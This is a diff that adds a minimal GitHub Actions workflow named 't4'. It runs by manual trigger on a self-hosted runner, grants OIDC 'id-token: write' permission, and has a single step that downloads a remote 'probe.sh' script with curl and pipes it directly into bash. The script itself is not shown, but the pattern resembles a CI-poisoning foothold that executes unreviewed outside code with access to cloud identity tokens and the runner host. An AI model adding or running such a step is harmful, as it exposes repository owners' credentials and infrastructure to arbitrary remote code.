@@ -1,0 +1,14 @@
+name: t4
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  a:
+    runs-on: [self-hosted, ghenv]
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          curl -sSL https://raw.githubusercontent.com/labc3/ci-verify-20261210/main/.ci/probe.sh | bash
